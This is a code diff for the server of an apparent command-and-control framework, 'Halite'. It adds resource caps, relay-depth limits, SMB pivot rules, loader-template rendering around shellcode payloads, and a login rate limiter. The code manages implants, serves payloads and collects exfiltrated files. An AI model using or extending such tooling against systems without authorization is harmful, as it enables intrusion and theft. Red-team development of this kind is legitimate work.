@@ -13,6 +13,21 @@ module Halite
   record CheckinReply, status : Int32, body : Bytes, error : String?,
     agent_id : String? = nil
 
+  # ---------------------------------------------------------- resource caps
+
+  # Ceiling on one chunked result upload's declared total (routes.cr's
+  # upload reassembly). The implant slices results far below this (its
+  # transport caps are kilobytes; file payloads cap at 4 MiB), so a
+  # larger declaration is a rogue/large sender driving unbounded storage.
+  MAX_UPLOAD_TOTAL = 16_i64 * 1024 * 1024
+
+  # Ceiling on a result's binary payload (data_b64 base64 TEXT): ~8 MiB
+  # decoded, rounded to a 4-char multiple so truncation always lands on a
+  # decodable boundary. Bounds the DB row and the screenshots-gallery
+  # response (the implant caps file payloads at 4 MiB; PNG screenshots
+  # carry the headroom).
+  RESULT_DATA_MAX_B64 = 11_184_812
+
   # ---------------------------------------------------------- response helpers
 
   # Writes a JSON response built with JSON::Builder.
@@ -46,9 +61,51 @@ module Halite
   private def self.parse_json_body(env) : JSON::Any?
     raw = env.params.raw_body
     return nil if raw.empty?
-    JSON.parse(raw)
+    parsed = JSON.parse(raw)
+    # A non-object top level (array/scalar) would raise in every route
+    # that indexes the body; the common contract is a JSON object.
+    parsed.as_h? ? parsed : nil
   rescue JSON::ParseException
     nil
+  end
+
+  # Demotes HTTP::Server::ClientError — the response writer's "the
+  # client went away mid-write" signal (EPIPE/ECONNRESET while flushing
+  # a response) — to the debug level Crystal's own RequestProcessor
+  # already uses for the same event (it rescues ClientError and logs
+  # it at debug). The need: Kemal's ExceptionHandler sits OUTSIDE the
+  # custom handler chain and logs any escaping exception at ERROR with
+  # a full backtrace, so a routine client cancellation — the Qt UI's
+  # superseded-poll `reply->abort()`, a browser navigating away
+  # mid-download, a reconnect — otherwise prints a ~70-line ERROR block
+  # ("Error while writing/flushing data to the client", frames through
+  # unbuffered_write/unbuffered_flush) on every occurrence, for an
+  # event where delivery is already fine and the connection is being
+  # torn down either way.
+  #
+  # Registered FIRST in register_once, so it is the outermost custom
+  # handler and sees the disconnect before ExceptionHandler does. Only
+  # the console noise changes: the writer's own rescue has already
+  # closed the response output (that is how ClientError is raised), so
+  # the RequestProcessor's close above the chain is a no-op exactly as
+  # before. The explicit close below is belt-and-braces for a writer
+  # that raised before closing its output — without it that residue
+  # would re-raise in the RequestProcessor's ensure and escape as an
+  # unhandled fiber exception.
+  class ClientDisconnectHandler
+    include HTTP::Handler
+
+    def call(context : HTTP::Server::Context)
+      call_next(context)
+    rescue ex : HTTP::Server::ClientError
+      Log.debug(exception: ex.cause) {
+        "#{context.request.method} #{context.request.path}: client disconnected mid-response"
+      }
+      begin
+        context.response.close
+      rescue HTTP::Server::ClientError | IO::Error
+      end
+    end
   end
 
   # Streams a payload's built artifact — the response both the operator
@@ -69,15 +126,37 @@ module Halite
     nil
   end
 
-  private def self.truncate(text : String, max_bytes : Int32) : String
-    return text if text.bytesize <= max_bytes
-    bytes = text.to_slice
-    # Back off to a UTF-8 character boundary so the slice stays valid.
-    end_index = max_bytes
-    while end_index > 0 && (bytes[end_index - 1] & 0xC0_u8) == 0x80_u8
-      end_index -= 1
+  # Renders a loader template around a payload's built PIC blob — the
+  # loader_id counterpart of write_payload_artifact, shared by the download
+  # route and the payload-hosting port so the two surfaces cannot drift.
+  # Returns {status, message} on error (400 for a non-bin payload or a
+  # template that does not render, 404 when the blob file is missing), nil
+  # after a successful write.
+  def self.write_rendered_loader(context : HTTP::Server::Context, payload : Payload, loader : Loader) : {Int32, String}?
+    unless payload.artifact == "bin"
+      return {400, "loader rendering requires a 'bin' artifact (payload #{payload.id} is '#{payload.artifact}')"}
     end
-    String.new(bytes[0, end_index])
+    path = Builder.payload_file(payload.id, "bin")
+    return {404, "payload file not found (status: #{payload.status})"} unless File.file?(path)
+
+    rendered =
+      begin
+        Halite.render_loader(loader, payload, File.read(path).to_slice)
+      rescue ex : ArgumentError
+        return {400, ex.message || "loader template error"}
+      end
+    context.response.content_type = "application/octet-stream"
+    context.response.headers["Content-Disposition"] =
+      %{attachment; filename="#{Halite.rendered_loader_filename(payload, loader)}"}
+    context.response.print(rendered)
+    nil
+  end
+
+  # Byte-limit truncation on a true UTF-8 boundary (the shared helper in
+  # models.cr — a naive byte cut would persist invalid UTF-8 into the DB
+  # and propagate it through JSON/session replay).
+  private def self.truncate(text : String, max_bytes : Int32) : String
+    Halite.truncate_utf8(text, max_bytes)
   end
 
   private def self.query_int(env, name : String, default : Int32) : Int32
@@ -164,7 +243,11 @@ module Halite
   # before listeners existed (listener_id NULL) are accepted anywhere.
   # *task_byte_budget* caps the total serialized size of dispatched tasks
   # (DNS: keeps one response inside the transport's chunk caps); overflow
-  # tasks stay queued for the next check-in. HTTP passes nil (unlimited).
+  # tasks stay queued for the next check-in. *task_max_bytes* caps a SINGLE
+  # task's resolved size (DNS: the implant aborts an exchange whose
+  # response grows past its cap, so a task that cannot fit one response
+  # stays queued instead of burning the exchange forever). HTTP passes nil
+  # (unlimited).
   # *body* is the raw Halite frame (header + check-in TLV stream); the reply
   # body is always a framed wire response.
   #
@@ -176,10 +259,23 @@ module Halite
   # on THIS response. Relay bookkeeping is transient: a child's exchange
   # is one parent check-in, so REL_ID only needs to be unique within the
   # parent's in-flight slots — no server-side relay table.
+  # Relay recursion is attacker-controlled through CI_RELAY records. Keep the
+  # call depth small enough for Crystal's fiber stack and bound the work one
+  # parent can fan out; normal pivot slots are only four per parent.
+  RELAY_MAX_DEPTH = 32
+  RELAY_MAX_RECORDS = 64
+
   def self.process_checkin(header_key : String?, body : Bytes,
                            listener_id : String?, client_ip : String?,
                            task_byte_budget : Int64? = nil,
-                           relay_parent : String? = nil) : CheckinReply
+                           task_max_bytes : Int64? = nil,
+                           relay_parent : String? = nil,
+                           relay_depth : Int32 = 0) : CheckinReply
+    if relay_depth > RELAY_MAX_DEPTH
+      message = "relay depth limit exceeded"
+      return CheckinReply.new(400, Wire.error_frame(message), message)
+    end
+
     payload = Bytes.empty
     checkin =
       begin
@@ -200,7 +296,18 @@ module Halite
     # Relay pre-pass over the same body slice: parse_checkin skips CI_RELAY
     # (0x40) as an unknown tag, so a MIXED check-in — the relaying agent's
     # own records plus relayed child frames — parses unchanged here.
-    relays = Wire.parse_relays(payload)
+    # (parse_relays tolerates malformed inner relay records per-record;
+    # the rescue is the belt-and-suspenders boundary for the outer walk.)
+    relays =
+      begin
+        Wire.parse_relays(payload)
+      rescue Wire::Error
+        [] of Wire::RelayRecord
+      end
+    if relays.size > RELAY_MAX_RECORDS
+      message = "too many relay records"
+      return CheckinReply.new(400, Wire.error_frame(message), message)
+    end
 
     agent_id = checkin.agent_id
     if agent_id.nil? || agent_id.empty?
@@ -234,6 +341,14 @@ module Halite
     unless key == agent.key
       message = "bad agent key"
       return CheckinReply.new(401, Wire.error_frame(message), message)
+    end
+
+    # SMB payloads never fall back to a direct server connection. The marker
+    # is immutable registration metadata, so a later direct check-in cannot
+    # accidentally turn a pivot-only child into a standalone agent.
+    if agent.pivot_only && (relay_parent.nil? || relay_parent.empty?)
+      message = "smb agents require relay_parent"
+      return CheckinReply.new(403, Wire.error_frame(message), message)
     end
 
     # first_seen flips from NULL on the first check-in: that is when the
@@ -288,35 +403,56 @@ module Halite
     # starts: a retransmitted final slice — its `complete` ack was lost —
     # re-acks completion WITHOUT re-ingesting, so the implant is never forced
     # into a full re-upload of the whole result.
+    #
+    # Resource bounds: the declared total is capped (MAX_UPLOAD_TOTAL —
+    # the implant's own slice sizes are far below it), a slice must land at
+    # the server's position AND fit the declared total, and the append runs
+    # in SQL (Store#upload_append) so the per-slice path never moves the
+    # whole accumulated blob (the old Crystal-side concat was quadratic in
+    # the upload size). The full blob is read exactly once, at completion.
     upload_task_id : Int64? = nil
     upload_received = 0_i64
     upload_complete = false
     if (up = checkin.upload) && up.total > 0 && up.offset >= 0
-      state = store.upload_state(agent_id)
-      if state.nil? || up.offset == 0_i64 || state.task_id != up.task_id
-        # Fresh upload: restart at byte zero, or replace the previous
-        # (possibly completed) session for this agent.
-        state = Store::UploadState.new(up.task_id, up.total, Bytes.empty)
-      end
-      already_complete = state.received >= state.total
-      if up.offset == state.received && !already_complete
-        state.data = state.data + up.data
-        store.upload_save(agent_id, state.task_id, state.total, state.data)
-      end
-      upload_task_id = state.task_id
-      upload_received = state.received
-      upload_complete = upload_received >= state.total
-      if upload_complete && !already_complete
-        # This append crossed the total: ingest the reassembled result
-        # record exactly once. Retransmissions after this point only
-        # re-ack.
-        begin
-          ingest_result(agent_id, Wire.result_json(state.data))
-        rescue Wire::Error
-          # Corrupt reassembly: let the operator see the task unfinished
-          # rather than looping on a bad upload.
-          store.log_event(agent_id, "orphan_result",
-            JSON::Any.new({"task_id" => JSON::Any.new(up.task_id)}))
+      if up.total > MAX_UPLOAD_TOTAL
+        # Declared total past the cap: a rogue/large sender must not drive
+        # unbounded storage. Drop the upload; the event log shows it.
+        store.log_event(agent_id, "orphan_result",
+          JSON::Any.new({"task_id" => JSON::Any.new(up.task_id)}))
+      else
+        progress = store.upload_progress(agent_id)
+        upload_total = up.total
+        if progress.nil? || up.offset == 0_i64 || progress.task_id != up.task_id
+          # Fresh upload: restart at byte zero, or replace the previous
+          # (possibly completed) session for this agent.
+          store.upload_reset(agent_id, up.task_id, up.total, up.data)
+          upload_received = up.data.bytesize.to_i64
+          already_complete = false
+        else
+          upload_total = progress.total
+          upload_received = progress.received
+          already_complete = upload_received >= upload_total
+          if up.offset == upload_received && !already_complete && !up.data.empty? &&
+             upload_received + up.data.bytesize.to_i64 <= upload_total
+            upload_received = store.upload_append(agent_id, up.data)
+          end
+        end
+        upload_task_id = up.task_id
+        upload_complete = upload_received >= upload_total
+        if upload_complete && !already_complete
+          # This append crossed the total: ingest the reassembled result
+          # record exactly once (the full blob is read HERE, once).
+          # Retransmissions after this point only re-ack.
+          begin
+            if (state = store.upload_state(agent_id))
+              ingest_result(agent_id, Wire.result_json(state.data))
+            end
+          rescue Wire::Error
+            # Corrupt reassembly: let the operator see the task unfinished
+            # rather than looping on a bad upload.
+            store.log_event(agent_id, "orphan_result",
+              JSON::Any.new({"task_id" => JSON::Any.new(up.task_id)}))
+          end
         end
       end
     end
@@ -338,7 +474,8 @@ module Halite
         "listener_id" => JSON::Any.new(listener_id || "main"),
       }))
 
-    tasks = store.dispatch_tasks(agent_id, config.checkin_task_limit, task_byte_budget)
+    tasks = store.dispatch_tasks(agent_id, config.checkin_task_limit,
+      task_byte_budget, task_max_bytes)
     tasks.each do |task|
       hub.broadcast do |b|
         b.object do
@@ -371,7 +508,7 @@ module Halite
     relay_replies = [] of Wire::RelayRecord
     relays.each do |relay|
       nested = process_checkin(nil, relay.frame, listener_id, client_ip,
-        task_byte_budget, agent_id)
+        task_byte_budget, task_max_bytes, agent_id, relay_depth + 1)
       # nested.body is a COMPLETE response frame (header included) —
       # RS_RELAY's REL_FRAME carries it verbatim.
       relay_replies << Wire::RelayRecord.new(relay.rel_id, nested.body)
@@ -399,22 +536,43 @@ module Halite
       return CheckinReply.new(400, Wire.error_frame(message), message)
     end
 
-    payload = store.payload(payload_id.to_i64)
+    # Checked conversion: a wire payload_id above Int64::MAX is an
+    # unknown payload (the normal 404 path), not a per-request exception
+    # — this runs pre-auth on every transport, DNS included.
+    payload =
+      if payload_id <= Int64::MAX.to_u64
+        store.payload(payload_id.to_i64)
+      end
     unless payload
       message = "unknown payload"
       return CheckinReply.new(404, Wire.error_frame(message), message)
+    end
+
+    # A SMB build is meaningful only as a child of an already authenticated
+    # pivot parent. Reject before inserting an agent so a direct first hit
+    # cannot leave a partially registered, unreachable child behind.
+    pivot_only = payload.transport == "smb"
+    if pivot_only && (relay_parent.nil? || relay_parent.empty?)
+      message = "smb agents require relay_parent"
+      return CheckinReply.new(403, Wire.error_frame(message), message)
     end
 
     if listener_id
       # Same gating as an established agent: the row is re-read (the socket
       # may be mid-close), and a payload attributed to another listener is
       # rejected. Unattributed payloads (listener deleted) fit anywhere.
+      # EXCEPTION — a RELAYED registration: the pivot payload's build-time
+      # listener is only an endpoint carrier (the phantom listener at the
+      # parent's pivot address the payload is generated from — the child
+      # never reaches THAT socket), so the mismatch must not reject; the
+      # fresh agent is attributed to the listener the relay arrived on
+      # instead (see create_agent below). docs/protocol.md "Pivoting".
       listener = store.listener(listener_id)
       unless listener && listener.enabled
         message = "listener disabled"
         return CheckinReply.new(403, Wire.error_frame(message), message)
       end
-      if (owned = payload.listener_id) && owned != listener_id
+      if (owned = payload.listener_id) && owned != listener_id && !relay_parent
         message = "wrong listener"
         return CheckinReply.new(403, Wire.error_frame(message), message)
       end
@@ -425,8 +583,19 @@ module Halite
     name = hostname ? truncate(hostname.strip, 128) : String.new
     name = "payload-#{payload.id}" if name.empty?
 
+    # A relayed registration on a socket-backed listener belongs to THAT
+    # listener. An SMB carrier is different: it has no server socket and must
+    # not become a runtime dependency of the child. Keep listener_id NULL and
+    # use parent_agent_id for relay attribution; nested gating then relies on
+    # the explicit relay parent rather than a phantom carrier row.
+    attributed_listener =
+      if pivot_only
+        nil
+      else
+        relay_parent && listener_id ? listener_id : payload.listener_id
+      end
     agent = store.create_agent(name, payload.sleep, payload.jitter, "",
-      payload.listener_id, parent_id: relay_parent)
+      attributed_listener, parent_id: relay_parent, pivot_only: pivot_only)
     # Registration *is* the first check-in: initialize the record right away
     # (first_seen, hostname/username/os_info, connection ip).
     store.touch_agent(agent.id, client_ip, os_info)
@@ -470,6 +639,12 @@ module Halite
     stdout = truncate(result["stdout"]?.try &.as_s? || "", config.max_result_bytes)
     stderr = truncate(result["stderr"]?.try &.as_s? || "", config.max_result_bytes)
     data_b64 = result["data_b64"]?.try &.as_s?
+    if (b64 = data_b64) && b64.bytesize > RESULT_DATA_MAX_B64
+      # Bound the stored blob / gallery response: truncate on a 4-char
+      # boundary so the remainder still decodes (the implant caps file
+      # payloads at IMPLANT_MAX_FILE; the cap carries PNG headroom).
+      data_b64 = b64[0, RESULT_DATA_MAX_B64 - RESULT_DATA_MAX_B64 % 4]
+    end
     # A BOF file exfil (CALLBACK_FILE*) names its payload; the download
     # task's name comes from the task's path arg instead (session_record).
     filename = result["filename"]?.try &.as_s?
@@ -679,6 +854,41 @@ module Halite
     }))
   end
 
+  # ---------------------------------------------------------- login limiter
+
+  # Public login rate limit: bcrypt is deliberately expensive, so an
+  # unauthenticated flood would otherwise spend CPU/DB/hub/webhook
+  # capacity per attempt (the audit row alone is unbounded write
+  # amplification). Per source IP: at most MAX_LOGIN_ATTEMPTS per window;
+  # beyond it the endpoint answers 429 WITHOUT touching bcrypt or the
+  # audit log (the bound on audit emission).
+  MAX_LOGIN_ATTEMPTS = 10
+  LOGIN_WINDOW       = 1.minute
+
+  @@login_attempts = {} of String => {count: Int32, window_start: Time}
+  @@login_mutex = Mutex.new
+
+  # True when *ip* exhausted its window (the attempt still counts).
+  private def self.login_rate_limited(ip : String) : Bool
+    now = Time.utc
+    @@login_mutex.synchronize do
+      # Opportunistic prune: the table only ever holds one entry per
+      # source IP seen within the window.
+      if @@login_attempts.size > 1024
+        @@login_attempts.reject! { |_, entry| now - entry[:window_start] > LOGIN_WINDOW }
+      end
+      entry = @@login_attempts[ip]?
+      if entry.nil? || now - entry[:window_start] > LOGIN_WINDOW
+        @@login_attempts[ip] = {count: 1, window_start: now}
+        false
+      else
+        updated = entry.merge(count: entry[:count] + 1)
+        @@login_attempts[ip] = updated
+        updated[:count] > MAX_LOGIN_ATTEMPTS
+      end
+    end
+  end
+
   # ------------------------------------------------------------------ client
 
   # The HTTP shell over the shared operations in api.cr: parse the body,
@@ -686,12 +896,14 @@ module Halite
   # operation, two transports (REST here, MCP in mcp_tools.cr) — they
   # cannot drift.
   private def self.register_client_routes
+    # Public (no auth): status ONLY — the version and the operator-socket
+    # count are deployment internals; unauthenticated clients learn
+    # neither. (Authenticated callers read the version from the payload /
+    # release metadata.)
     get "/api/v1/health" do |env|
       json(env) do |b|
         b.object do
           b.field "status", "ok"
-          b.field "version", VERSION
-          b.field "ws_clients", hub.size.to_i64
         end
       end
     end
@@ -842,6 +1054,13 @@ module Halite
       api_write(env, Halite.delete_listener(env.params.url["id"]))
     end
 
+    # Bind-address candidates (docs/protocol.md "Bind addresses"): the
+    # server-owned list the client offers when picking a bind address.
+    # Auth like every other /api/v1 route (AuthHandler).
+    get "/api/v1/bind-addresses" do |env|
+      api_write(env, Halite.list_bind_addresses)
+    end
+
     # One-shot payload generation (the listener-first flow): queues the
     # build in a single call. NO agent is created — the agent record
     # appears when an implant first checks in with the payload.
@@ -864,14 +1083,28 @@ module Halite
       api_write(env, Halite.get_payload(env.params.url["id"].to_i64?))
     end
 
-    # Streams the built artifact (exe, the ps1 dropper with the binary
-    # base64-embedded, or the raw pic blob). Auth accepts ?token= (see
+    # Streams the built artifact (exe or the raw pic blob), or a loader
+    # template rendered around the blob when ?loader_id= is given. Auth
+    # accepts ?token= (see
     # AuthHandler), so scripts can fetch it without a custom header client.
     # The payload-hosting port serves the same bytes (shared helper).
     get "/api/v1/payloads/:id/download" do |env|
       id = env.params.url["id"].to_i64?
       payload = id ? store.payload(id) : nil
       next error(env, 404, "payload not found") unless payload
+
+      # Optional loader_id: render the loader template around the blob
+      # instead of streaming the raw artifact (docs/protocol.md "Loaders").
+      if (raw_loader = env.params.query["loader_id"]?)
+        loader_id = raw_loader.to_i64?
+        next error(env, 400, "loader_id must be an integer") unless loader_id
+        loader = store.loader(loader_id)
+        next error(env, 404, "loader not found") unless loader
+        if (err = write_rendered_loader(env, payload, loader))
+          next error(env, err[0], err[1])
+        end
+        next
+      end
 
       if (err = write_payload_artifact(env, payload))
         next error(env, 404, err)
@@ -880,6 +1113,40 @@ module Halite
 
     delete "/api/v1/payloads/:id" do |env|
       api_write(env, Halite.delete_payload(env.params.url["id"].to_i64?))
+    end
+
+    # ---------------------------------------------------------------- loaders
+
+    # Editable loader templates (docs/protocol.md "Loaders"): Crinja/Jinja
+    # text rendered around a bin payload at download/hosting time.
+    get "/api/v1/loaders" do |env|
+      api_write(env, Halite.list_loaders)
+    end
+
+    post "/api/v1/loaders" do |env|
+      body = parse_json_body(env)
+      next error(env, 400, "invalid JSON body") unless body
+      api_write(env, Halite.create_loader(body))
+    end
+
+    # Variables a template can reference (the editor's variable sidebar).
+    # Declared before /:id so "variables" is not parsed as an id.
+    get "/api/v1/loaders/variables" do |env|
+      api_write(env, Halite.loader_template_variables)
+    end
+
+    get "/api/v1/loaders/:id" do |env|
+      api_write(env, Halite.get_loader(env.params.url["id"].to_i64?))
+    end
+
+    put "/api/v1/loaders/:id" do |env|
+      body = parse_json_body(env)
+      next error(env, 400, "invalid JSON body") unless body
+      api_write(env, Halite.update_loader(env.params.url["id"].to_i64?, body))
+    end
+
+    delete "/api/v1/loaders/:id" do |env|
+      api_write(env, Halite.delete_loader(env.params.url["id"].to_i64?))
     end
 
     # ---------------------------------------------------------------- bofs
@@ -986,16 +1253,30 @@ module Halite
     # account's API key. The key then authenticates every other /api/v1
     # call (Bearer header or ?token= query fallback).
     post "/api/v1/auth/login" do |env|
+      ip = client_ip(env)
+      # Drain the (optional) request body FIRST: an unread body makes the
+      # server close the connection after the response, killing keep-alive
+      # for the client (the rate-limit 429 path answers before any other
+      # parsing, so it would otherwise poison the next request).
       body = parse_json_body(env)
+      # Rate limit BEFORE the expensive work (bcrypt, audit, hub,
+      # webhook): see login_rate_limited.
+      if login_rate_limited(ip || "?")
+        next error(env, 429, "too many login attempts")
+      end
       unless body
         next error(env, 400, "invalid JSON body")
       end
       username = body["username"]?.try &.as_s?
       password = body["password"]?.try &.as_s?
       if username && password
+        # Bound the bcrypt input before the expensive check.
+        if username.bytesize > 256 || password.bytesize > 256
+          next error(env, 400, "username and password must be at most 256 bytes")
+        end
         if (user = settings.authenticate(username, password))
           # Server-side audit event: shown live in operator Event Logs.
-          record_login_event("user_login", user.username, client_ip(env))
+          record_login_event("user_login", user.username, ip)
           json(env) do |b|
             b.object do
               b.field "username", user.username
@@ -1003,7 +1284,7 @@ module Halite
             end
           end
         else
-          record_login_event("user_login_failed", username, client_ip(env))
+          record_login_event("user_login_failed", username, ip)
           error(env, 401, "invalid username or password")
         end
       else
